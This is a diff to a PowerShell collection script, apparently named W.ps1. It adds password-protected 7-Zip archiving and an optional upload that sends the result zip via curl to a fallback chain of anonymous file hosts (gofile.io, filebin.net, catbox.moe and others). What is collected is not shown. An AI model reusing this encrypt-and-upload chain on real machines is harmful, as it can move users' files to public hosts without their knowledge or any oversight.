@@ -23,7 +23,9 @@ Output style: SUMMARY ONLY.
 param(
     [switch]$AllUsers,
     [string]$Out = "",
-    [string]$Zip = ""
+    [string]$Zip = "",
+    [string]$ZipPass = "",
+    [switch]$Upload
 )
 
 $ErrorActionPreference = 'SilentlyContinue'
@@ -406,7 +408,23 @@ if ($Zip) {
         $ErrorActionPreference = 'Continue'
         $zipOK   = $false
         $zipNote = ''
-        try {
+        if ($ZipPass) {
+            $sevenZ = @("$env:ProgramFiles\7-Zip\7z.exe", "${env:ProgramFiles(x86)}\7-Zip\7z.exe",
+                         "$env:LOCALAPPDATA\Programs\7-Zip\7z.exe", "$env:SystemRoot\Temp\7zr.exe", "$env:TEMP\7zr.exe") |
+                      Where-Object { Test-Path $_ } | Select-Object -First 1
+            if ($sevenZ) {
+                Prog ("    [zip] encrypting with password via: $sevenZ") DarkGray
+                try {
+                    & $sevenZ a -tzip "-p$ZipPass" -mx=5 -y $fullZip "$stage\*" | Out-Null
+                    if ((Test-Path $fullZip) -and ((Get-Item $fullZip).Length -gt 200)) { $zipOK = $true; $zipNote = 'password-protected zip' }
+                    else { throw "7z produced empty archive" }
+                } catch { $zipNote = '7z: ' + $_.Exception.Message }
+            } else {
+                Prog "    [!] no 7z found - ZIP will be UNPROTECTED (put 7zr.exe beside W.ps1 for AES)" Yellow
+            }
+        }
+        if (-not $zipOK) {
+            try {
             Add-Type -AssemblyName System.IO.Compression.FileSystem
             if (Test-Path $fullZip) { Remove-Item $fullZip -Force }
             # includeBaseDir=false => entries are our short item names, nested content preserved
@@ -422,6 +440,7 @@ if ($Zip) {
                 $zipNote += ' | retry: ' + $_.Exception.Message
             }
         }
+        }
         $ErrorActionPreference = $prevEAP
 
         if ($zipOK) {
@@ -431,7 +450,7 @@ if ($Zip) {
             elseif ($zipBytes -ge 1KB) { $zipSize = ("{0:N0} KB" -f ($zipBytes / 1KB)) }
             else                      { $zipSize = "$zipBytes B" }
             Out ""
-            Out ("COLLECTED {0} item(s) -> {1}  ({2})" -f $okCount, $fullZip, $zipSize) Green
+            Out ("COLLECTED {0} item(s) -> {1}  ({2}){3}" -f $okCount, $fullZip, $zipSize, $(if($zipNote){" [$zipNote]"}else{''})) Green
         } else {
             # FALLBACK: keep the raw collected folder so the run is NEVER empty-handed
             $folderOut = "$fullZip.d"
@@ -452,7 +471,94 @@ if ($Zip) {
     }
 }
 
-# ---------- Save log ----------
+# ---------- Optional: upload result zip to a public host ----------
+if ($Upload) {
+    $fullZipU = if ([string]$Zip -and ([System.IO.Path]::IsPathRooted($Zip))) { $Zip } elseif ($Zip) { Join-Path $PWD.ProviderPath $Zip } else { '' }
+    if (-not $fullZipU -or -not (Test-Path $fullZipU)) {
+        Out ""
+        Out "UPLOAD SKIPPED - no result zip found (use -Zip together with -Upload)." Yellow
+    } else {
+        $fwd  = $fullZipU.Replace('\', '/')
+        $name = [System.IO.Path]::GetFileName($fullZipU)
+        $lenB = (Get-Item $fullZipU).Length
+        Out ""
+        Out ("UPLOADING {0} ({1:N2} MB) ..." -f $name, ($lenB / 1MB)) Cyan
+        # Use the REAL system curl (WindowsApps-packaged shims may deny execution)
+        $curlCmd = "$env:SystemRoot\System32\curl.exe"
+        if (-not (Test-Path $curlCmd)) { $curlCmd = 'curl.exe' }
+        $upLink = ''
+        $upHost = ''
+
+        # 1. gofile.io - huge files, no auth, two-step API
+        try {
+            Prog "    [1/5] gofile.io ..." DarkGray
+            $srvsRaw = & $curlCmd -s --max-time 25 'https://api.gofile.io/servers'
+            if ("$srvsRaw" -match '"name":"([^"]+)"') {
+                $gserver = $Matches[1]
+                $resp = & $curlCmd -s --max-time 1500 -F "file=@$fwd" "https://$gserver.gofile.io/contents/uploadfile"
+                if ("$resp" -match '"downloadPage":"([^"]+)"') { $upLink = $Matches[1]; $upHost = 'gofile.io' }
+            }
+        } catch {}
+        if (-not $upLink) { Prog "    [1/5] failed" Yellow }
+
+        # 2. filebin.net - proven with 200+ MB files, link lives ~6 days
+        if (-not $upLink) {
+            try {
+                Prog "    [2/5] filebin.net ..." DarkGray
+                $bin2 = "wtscan" + (Get-Date -Format 'MMddHHmmss')
+                $url2 = "https://filebin.net/$bin2/$name"
+                $null = & $curlCmd -s --max-time 1500 -X POST --data-binary "@$fwd" -H "Content-Type: application/octet-stream" $url2
+                $code2 = (& $curlCmd -s -o NUL -w '%{http_code}' --max-time 60 -I $url2)
+                if ("$code2" -match '^3|^2') { $upLink = $url2; $upHost = 'filebin.net' }
+            } catch {}
+            if (-not $upLink) { Prog "    [2/5] failed" Yellow }
+        }
+
+        # 3. brewpage.app - simple one-call API, direct page link
+        if (-not $upLink) {
+            try {
+                Prog "    [3/5] brewpage.app ..." DarkGray
+                $resp3 = & $curlCmd -s --max-time 900 -F "file=@$fwd" 'https://brewpage.app/api/files'
+                if ("$resp3" -match '"link":"(https[^"]+)"') { $upLink = $Matches[1]; $upHost = 'brewpage.app' }
+            } catch {}
+            if (-not $upLink) { Prog "    [3/5] failed" Yellow }
+        }
+
+        # 4. catbox.moe - permanent storage, max ~200 MB
+        if (-not $upLink) {
+            if ($lenB -lt 195MB) {
+                try {
+                    Prog "    [4/5] catbox.moe ..." DarkGray
+                    $resp4 = & $curlCmd -s --max-time 900 -F 'reqtype=fileupload' -F "fileToUpload=@$fwd" 'https://catbox.moe/user/api.php'
+                    if ("$resp4" -match '(https://files\.catbox\.moe/\S+)') { $upLink = ($Matches[1]).Trim(); $upHost = 'catbox.moe' }
+                } catch {}
+                if (-not $upLink) { Prog "    [4/5] failed" Yellow }
+            } else { Prog "    [4/5] skip catbox.moe (file > 195 MB)" DarkGray }
+        }
+
+        # 5. yukiapi.site -> yukisbox.com twin fallback (~<128 MB each behind Cloudflare)
+        if (-not $upLink -and $lenB -lt 120MB) {
+            foreach ($h5 in @('yukiapi.site','yukisbox.com')) {
+                if ($upLink) { break }
+                try {
+                    Prog "    [5/5] $h5 ..." DarkGray
+                    $resp5 = & $curlCmd -s --max-time 900 -F "file=@$fwd" "https://$h5/upload"
+                    if ("$resp5" -match '"url":"(https[^"]+)"') { $upLink = $Matches[1]; $upHost = $h5 }
+                } catch {}
+                if (-not $upLink) { Prog "    [5/5] $h5 failed" Yellow }
+            }
+        }
+
+        if ($upLink) {
+            Out ("UPLOADED -> {0}   [{1}]" -f $upLink, $upHost) Green
+            try { [System.IO.File]::WriteAllText("$fullZipU.link.txt", $upLink); Prog "    link saved beside zip: $fullZipU.link.txt" DarkGray } catch {}
+        } else {
+            Out "UPLOAD FAILED - every host rejected the file; the zip remains on disk." Red
+        }
+    }
+}
+
+
 if ($Out) {
     # Save a clean UTF-8 (with BOM) report readable on any Windows
     $dir = Split-Path $Out -Parent
